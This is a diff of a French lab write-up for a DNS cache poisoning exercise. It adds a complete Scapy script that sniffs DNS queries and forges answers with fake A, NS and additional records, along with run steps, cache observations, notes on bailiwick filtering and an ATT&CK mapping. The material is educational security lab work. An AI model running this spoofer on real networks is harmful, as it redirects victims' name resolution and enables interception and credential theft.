@@ -148,38 +148,83 @@ En interrogeant directement le nameserver de l'attaquant, on obtient la **fausse
 > Objectif de la Task 2 : faire en sorte que la commande (b), **sans `@`**, renvoie
 > elle aussi `1.2.3.5` — sans que l'utilisateur n'interroge jamais l'attaquant.
 
-## Task 2 — Cache poisoning du DNS local (à compléter)
+## Task 2 — Cache poisoning du DNS local
 
 ### Principe
 Plutôt que de spoofer la réponse vers l'utilisateur à chaque requête, on empoisonne
 le **cache du serveur DNS local** : une seule réponse forgée suffit, et l'effet dure
-jusqu'à expiration du TTL (ici 259200 s = 3 jours).
+jusqu'à expiration du TTL (259200 s ≈ 3 jours). Toute victime utilisant ce DNS local
+sera trompée, sans action supplémentaire de l'attaquant.
 
 ### Préparatifs
-- Interface du réseau 10.9.0.0/24 : `br-________` (relevée avec `ip addr`)
-- Nom spoofé choisi : `www.example.___` (⚠️ rester cohérent : filtre, dig, zone)
-- Vider le cache avant chaque essai : `rndc flush` (sur le DNS local)
+- Interface du réseau 10.9.0.0/24 : `br-________` (relevée via `ip -br addr | grep 10.9.0`)
+- Nom spoofé : `www.example.com` (cohérent entre filtre de sniff, dig et zone)
+- Cache vidé avant chaque essai : `rndc flush` sur le DNS local
+- Internet fonctionnel (NAT du routeur réparé, cf. section précédente)
+
+### Code — `dns_attack.py`
+```python
+#!/usr/bin/env python3
+from scapy.all import *
+
+IFACE = "br-xxxxxxxxxxxx"      # interface du réseau 10.9.0.0/24
+NAME  = "www.example.com"
+
+def spoof_dns(pkt):
+    if (DNS in pkt and NAME in pkt[DNS].qd.qname.decode('utf-8')):
+        IPpkt  = IP(dst=pkt[IP].src, src=pkt[IP].dst)      # on se fait passer pour le serveur légitime
+        UDPpkt = UDP(dport=pkt[UDP].sport, sport=53)
+
+        Anssec = DNSRR(rrname=pkt[DNS].qd.qname, type='A',   # Answer (Task 2)
+                       ttl=259200, rdata='1.2.3.5')
+        NSsec  = DNSRR(rrname='example.com', type='NS',      # Authority (Task 3)
+                       ttl=259200, rdata='ns.attacker32.com')
+        Addsec = DNSRR(rrname='ns.attacker32.com', type='A', # Additional (Task 5)
+                       ttl=259200, rdata='10.9.0.153')
+
+        DNSpkt = DNS(id=pkt[DNS].id, qd=pkt[DNS].qd, aa=1, rd=0, qr=1,
+                     qdcount=1, ancount=1, nscount=1, arcount=1,
+                     an=Anssec, ns=NSsec, ar=Addsec)
+        send(IPpkt/UDPpkt/DNSpkt, verbose=0)
+        print(f"[+] Réponse forgée envoyée pour {NAME}")
+
+sniff(iface=IFACE, filter='udp and dst port 53', prn=spoof_dns)
+```
 
 ### Déroulé
 1. (DNS local) `rndc flush`
-2. (Attaquant) lancer le script de sniff/spoof
+2. (Attaquant) `python3 /volumes/dns_attack.py` — laisser tourner
 3. (User) `dig www.example.com`
-4. (User) vérifier la réponse = `1.2.3.5`  ← capture "après"
-5. (DNS local) `rndc dumpdb -cache ; cat /var/cache/bind/dump.db`  ← fausses entrées en cache
-
-### Code — `dns_attack.py` (extrait clé)
-```python
-# à compléter / coller l'extrait utilisé
-```
+4. (DNS local) `rndc dumpdb -cache` puis inspecter le cache
 
 ### Observations
-- [ ] `dig www.example.com` renvoie `1.2.3.5` sans `@`
-- [ ] Le cache du DNS local contient la fausse entrée A (+ NS/Additional ajoutés par le script, Tasks 3 & 5)
+- **`dig www.example.com` (sans `@`) renvoie `1.2.3.5`** — le DNS local sert la fausse
+  réponse depuis son cache, alors que l'utilisateur n'a jamais interrogé l'attaquant.
+- **Cache empoisonné** — le dump du cache contient :
+  - `www.example.com. 259200 IN A 1.2.3.5` (section Answer)
+  - `example.com. 259200 IN NS ns.attacker32.com.` (section Authority, Task 3) → **tout
+    le domaine** `example.com` est désormais résolu par le serveur de l'attaquant, pas
+    seulement `www`. C'est la réponse à « pour quels noms ? ».
+- **Task 5 (section Additional)** — l'entrée `ns.attacker32.com A 10.9.0.153` est
+  **hors de la zone `example.com`** (elle appartient à `attacker32.com`). BIND applique
+  une règle de *bailiwick* : il n'accepte en cache que les enregistrements relevant de
+  l'autorité du serveur qui répond. Une entrée hors-zone (et a fortiori une entrée
+  sans rapport comme `www.facebook.com`) est **rejetée**. C'est le point intéressant :
+  on ne peut pas injecter n'importe quoi, seulement ce qui est « dans le périmètre ».
 
 ### Questions du débrief
-- **Combien de temps la victime reste-t-elle trompée ?** → tant que l'entrée est en cache, soit le TTL (259200 s ≈ 3 j), ou jusqu'à un `rndc flush`.
-- **Pour quels noms ?** → à remplir selon ce que le script injecte (juste `www.example.com`, ou tout le domaine via le faux NS de la Task 3).
+- **Combien de temps la victime reste-t-elle trompée ?** → jusqu'à expiration du TTL
+  (259200 s ≈ 3 jours) ou un `rndc flush`. L'attaquant n'a eu à spoofer qu'une fois.
+- **Pour quels noms ?** → grâce au faux NS (Task 3), **tous** les noms de `example.com`
+  (`www`, `mail`, etc.), pas uniquement celui attaqué.
+
+### Pourquoi ça marche (confiance trompée)
+Le DNS local fait confiance à la **première** réponse plausible (bon ID de transaction,
+bon port). Le labo facilite l'attaque en fixant le port source à 33333 et en désactivant
+DNSSEC. Sans ces simplifications (port aléatoire + signatures DNSSEC), la réponse forgée
+serait rejetée.
 
 ## ATT&CK & CIA
 - **T1557** Adversary-in-the-Middle · Tactiques : Credential Access, Collection
-- Pilier CIA : **Intégrité** (on falsifie la résolution de noms) → redirige la victime où l'attaquant veut.
+- Pilier CIA : **Intégrité** (on falsifie la résolution de noms) → redirige la victime.
+<img width="1512" height="447" alt="image" src="https://github.com/user-attachments/assets/3288976d-477e-462f-a8be-4cbc20d772c1" />
